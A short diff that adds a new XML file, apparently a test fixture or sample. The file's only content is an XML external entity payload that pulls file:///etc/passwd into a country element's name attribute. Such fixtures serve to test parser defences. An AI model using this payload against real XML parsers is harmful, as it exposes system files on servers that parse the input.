@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE country [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<country name="&xxe;"/>
